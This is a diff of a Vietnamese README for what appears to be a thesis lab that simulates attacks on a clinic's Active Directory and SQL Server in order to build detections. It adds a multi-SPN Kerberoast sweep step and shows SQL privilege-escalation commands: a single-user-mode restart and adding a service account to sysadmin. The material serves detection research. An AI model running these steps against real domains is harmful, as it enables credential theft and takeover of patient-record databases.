@@ -111,11 +111,11 @@ WS01 cần thêm `Rubeus.exe` (GhostPack, repo không kèm) trong `C:\Tools`.
 ```powershell
 cd C:\HUST-DATN-20261-AD-Clinic-Detection\01_clinic_lab_and_noise\iac_goad_light_custom\aws_powershell_bootstrap
 .\01_DC01_Stage1_InstallForest.ps1      # lần 1: đổi tên DC01 + reboot. RDP lại, chạy lại -> dựng forest clinic.local, tự reboot
-.\02_DC01_Stage2_ConfigureAD_Audit.ps1  # đăng nhập CLINIC\Administrator; 200 user + telemetry 1644/4769/4624/4625 + Sysmon
+.\02_DC01_Stage2_ConfigureAD_Audit.ps1  # đăng nhập CLINIC\Administrator; 205 user + telemetry 1644/4769/4624/4625 + Sysmon
 ```
 Chỉ chạy script 01 2 lần. Nếu chạy lần 3 báo `'DomainLevel' was not recognized` thì máy đã là DC rồi; kiểm tra bằng `(Get-CimInstance Win32_ComputerSystem).DomainRole` = 5 rồi sang script 02.
 
-Script 02 tạo 6 OU, 5 group, 200 định danh (2 service account, 3 IT_Admin, 60 BS, 100 YT, 35 LT).
+Script 02 tạo 6 OU, 5 group, 205 định danh (7 service account: HIS_Database, HIS_Sync, Monitoring, PACS, LIS, HIS_Report, Backup_SQL; + 3 IT_Admin, 60 BS, 100 YT, 35 LT).
 
 Kiểm tra:
 ```powershell
@@ -148,7 +148,7 @@ sqlcmd -S localhost -E -C -Q "SELECT name,is_state_enabled FROM sys.server_audit
 sqlcmd -S localhost -E -C -Q "SELECT name,is_state_enabled FROM sys.server_audit_specifications;"
 sqlcmd -S localhost -E -C -d HIS_ClinicDB -Q "SELECT name,is_state_enabled FROM sys.database_audit_specifications;"
 
-# (d) 50 bệnh án mẫu  (e) Firewall + share
+# (d) 150 bệnh án mẫu  (e) Firewall + share
 sqlcmd -S localhost -E -C -d HIS_ClinicDB -Q "SELECT COUNT(*) FROM dbo.HoSoBenhAn;"
 Get-NetFirewallRule -DisplayName "Allow_MSSQL_1433"; Get-SmbShare -Name "BenhAn$"
 
@@ -182,10 +182,11 @@ cd C:\HUST-DATN-20261-AD-Clinic-Detection\01_clinic_lab_and_noise\business_noise
 .\Invoke-ClinicNoiseSoak.ps1
 ```
 - Trên WS01 driver chạy phần đồng bộ HIS bằng `Start-Process -Credential CLINIC\SVC_HIS_Sync`; output ghi ở `C:\Users\Public\his_sync_*.log`. Log rỗng hoặc báo lỗi đăng nhập -> kiểm tra mật khẩu `SVC_HIS_Sync` và kiểm tra §4.3(f).
+- Trên WS01 driver cũng chạy phần monitoring health-check bằng `Start-Process -Credential CLINIC\SVC_Monitoring` (xin vé cho 2 SQL instance mỗi chu kỳ); output ở `C:\Users\Public\sql_monitoring_healthcheck.log`. Đây là **nền hợp lệ đa-SPN** cho SC2-V3: nhờ có 1 client hợp lệ xin vé 2 SPN, ngưỡng `auto` của SC2-V3 ra 3 có căn cứ và FP là mẫu âm thật. Không ghi ground truth. `-SkipMonitoring` nếu chưa tạo `SVC_Monitoring`.
 - Kiểm tra ngay sau khi soak xong, trước khi tấn công: SRV02 phải có 33205 SELECT của HIS (§8.4). Bằng 0 -> truy vấn HIS lỗi, xem `his_sync_*.log`; thiếu phần này thì baseline của SC3 sai.
 - Đổi bộ nhiễu: thêm `-Seed <số>`. Hai lần chạy phải chọn 2 seed cách xa nhau (vd `20225135` và `20260002`), vì phần giao ca dùng `seed + số tuần` nên 2 seed liền nhau sẽ trùng một phần nhiễu.
 - `-SkipITAdmin` nếu tài khoản chưa có quyền reset mật khẩu; `-SkipBackup` nếu chưa tạo `C:\SQLBackup`.
-- Muốn nhiễu chạy nền liên tục thay cho driver: `.\Register-ClinicNoiseScheduledTasks.ps1` trên WS01 (task sync chạy dưới `SVC_HIS_Sync`, cần quyền *Log on as a batch job* trên WS01).
+- Muốn nhiễu chạy nền liên tục thay cho driver: `.\Register-ClinicNoiseScheduledTasks.ps1` trên WS01 (3 task: giao ca dưới SYSTEM, sync dưới `SVC_HIS_Sync`, monitoring dưới `SVC_Monitoring`; cả `SVC_HIS_Sync` và `SVC_Monitoring` cần quyền *Log on as a batch job* trên WS01).
 
 ---
 
@@ -212,14 +213,21 @@ cd ...\scenario_02_kerberoast_opsec
 Start-Sleep 15                       # tách mốc 2 pha
 .\evasion_aes256_opsec_0x12.ps1      # 2B - .NET native
 .\variant_lowslow_single_ticket_0x12.ps1   # 2C (chỉ lần thu đánh giá): tự chờ 60 giây, xóa cache vé, xin đúng 1 vé
+Start-Sleep 15
+.\attack_kerberoast_sweep_multi_spn.ps1 -Spns 'HTTP/pacs.clinic.local','HTTP/lis.clinic.local','MSSQLSvc/srv02.clinic.local:1434','MSSQLSvc/backup.clinic.local:1433'     # 2D - quét NHIỀU SPN → nhiều 4769 cùng client, V3 value_count bắt. TRUYỀN TAY -Spns để KHÔNG quét LDAP (tránh 1644 lạc thành FP giả của SC1).
 ```
 > Biến thể 2C chỉ chạy ở lần thu dùng để ĐÁNH GIÁ, KHÔNG dùng lúc tune ngưỡng V3 (giữ tính độc lập tune/test).
+> Pha 2D (sweep) cần các SPN đã được tạo ở Phần AD (`Import-ClinicADUsers.ps1` tự tạo 4 tài khoản dịch vụ có SPN); không cần bước thủ công.
 
 ### 7.3 Kịch bản 3 (SRV02: P2 leo quyền, rồi P3->P4->P5)
-`SVC_HIS_Database` là Windows login -> dùng `runas /netonly`, không `-U/-P`.
+PHẢI chạy trong phiên của chính `CLINIC\SVC_HIS_Database`, nếu không mọi 33205 sẽ bị gán cho `Administrator` (sai thủ phạm, biến TP thành FP). `runas /netonly` KHÔNG đổi token cục bộ nên không dùng được; phải mở phiên đầy đủ:
 ```powershell
-# P2 (quyền local-admin của SVC_HIS_Database). Ghi mốc P2, thiếu thì cảnh báo role-change bị gán nhầm thành FP:
-function Moc($n) { $n, "", (Get-Date).ToString('yyyy-MM-dd HH:mm:ss.fffffff') | Out-File C:\ground_truth_sql.log -Append }
+# Mở phiên local của SVC_HIS_Database (cần quyền "Log on as a batch job"/"Allow log on locally" cho tài khoản này
+# trên SRV02: secpol.msc -> Local Policies -> User Rights Assignment). Mật khẩu: xem Import-ClinicADUsers.ps1.
+runas /user:CLINIC\SVC_HIS_Database "powershell -NoExit -ExecutionPolicy Bypass"
+# Trong cửa sổ mới (whoami phải ra clinic\svc_his_database) chạy tiếp các lệnh dưới:
+# P2 (quyền local-admin của SVC_HIS_Database). Ghi mốc P2 (UTC), thiếu thì role-change bị gán nhầm thành FP:
+function Moc($n) { $n, "", (Get-Date).ToUniversalTime().ToString('yyyy-MM-dd HH:mm:ss.fffffff') | Out-File C:\ground_truth_sql.log -Append }
 Moc P2_BatDau
 net stop MSSQLSERVER ; net start MSSQLSERVER /m
 sqlcmd -S localhost -E -C -Q "ALTER SERVER ROLE sysadmin ADD MEMBER [CLINIC\SVC_HIS_Database];"
@@ -261,9 +269,9 @@ Sau một lần tấn công, bệnh án đã bị xóa, audit đã tắt, `SVC_H
 cd C:\HUST-DATN-20261-AD-Clinic-Detection\01_clinic_lab_and_noise\his_mssql_database
 sqlcmd -S localhost -E -C -Q "ALTER SERVER ROLE sysadmin DROP MEMBER [CLINIC\SVC_HIS_Database];"
 sqlcmd -S localhost -E -C -Q "EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',0; RECONFIGURE; EXEC sp_configure 'show advanced options',0; RECONFIGURE;"
-sqlcmd -S localhost -E -C -i .\Init_HIS_EMR_Schema.sql            # nạp lại 50 bệnh án; báo user đã tồn tại là bình thường
+sqlcmd -S localhost -E -C -i .\Init_HIS_EMR_Schema.sql            # nạp lại 150 bệnh án; báo user đã tồn tại là bình thường
 sqlcmd -S localhost -E -C -i .\Configure_SQL_Server_Audit_33205.sql
-# -> chạy lại khối kiểm tra §4.3 (c) và (d): 3 audit = 1, đủ 50 bệnh án
+# -> chạy lại khối kiểm tra §4.3 (c) và (d): 3 audit = 1, đủ 150 bệnh án
 
 # DC01: mở khóa và trả mật khẩu các tài khoản mà bộ nhiễu đã khóa/reset
 Search-ADAccount -LockedOut | Unlock-ADAccount
